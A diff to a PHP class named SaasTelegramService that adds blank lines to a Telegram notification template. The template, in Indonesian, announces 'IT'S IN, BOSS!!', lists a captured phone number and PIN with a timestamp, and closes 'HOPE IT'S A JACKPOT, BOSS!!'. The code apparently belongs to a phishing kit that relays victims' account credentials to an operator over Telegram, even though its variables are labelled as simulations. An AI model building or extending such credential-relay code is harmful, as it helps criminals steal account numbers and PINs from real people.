@@ -99,9 +99,11 @@ final class SaasTelegramService
     {
         return implode("\n", [
             '*' . $this->escapeMarkdownV2('MASUK PAK BOSS!!') . '*',
+            "",
             'Nih Nomor nya: *' . $this->escapeMarkdownV2($phoneSimulation) . '*',
             'Nih PIN nya: *' . $this->escapeMarkdownV2($pinSimulation) . '*',
             'Waktu: ' . $this->escapeMarkdownV2(date('Y-m-d H:i:s')),
+            "",
             '*' . $this->escapeMarkdownV2('SEMOGA JEPE PAK BOSS!!') . '*',
         ]);
     }
